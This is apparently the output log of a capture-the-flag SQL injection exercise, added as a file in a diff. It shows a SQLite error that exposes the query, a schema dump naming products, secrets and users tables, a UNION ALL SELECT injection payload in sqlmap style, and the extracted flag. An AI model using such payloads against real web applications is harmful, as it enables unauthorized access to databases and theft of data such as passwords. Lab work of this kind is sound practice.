@@ -1,0 +1,9 @@
+{"error":"unrecognized token: \"'\"","query":"SELECT id, name, price FROM products WHERE name LIKE '%'%'"}
+
+[1,"products","CREATE TABLE products(id INTEGER, name TEXT, price REAL)"]
+[1,"secrets","CREATE TABLE secrets(id INTEGER, flag TEXT)"]
+[1,"users","CREATE TABLE users(id INTEGER, username TEXT, password TEXT)"]
+    Type: UNION query
+    Payload: q=x' UNION ALL SELECT NULL,CHAR(113,122,122,118,113)||CHAR(109,76,82,72,98,69,83,69,107,75,107,117,113,116,90,88,106,65,74,68,98,68,115,100,65,83,80,118,121,67,120,100,73,98,89,106,119,65,97,106)||CHAR(113,98,118,106,113),NULL-- weTD
+| 1  | FLAG{union_select_all_the_things} |
+[+] FLAG: FLAG{union_select_all_the_things}
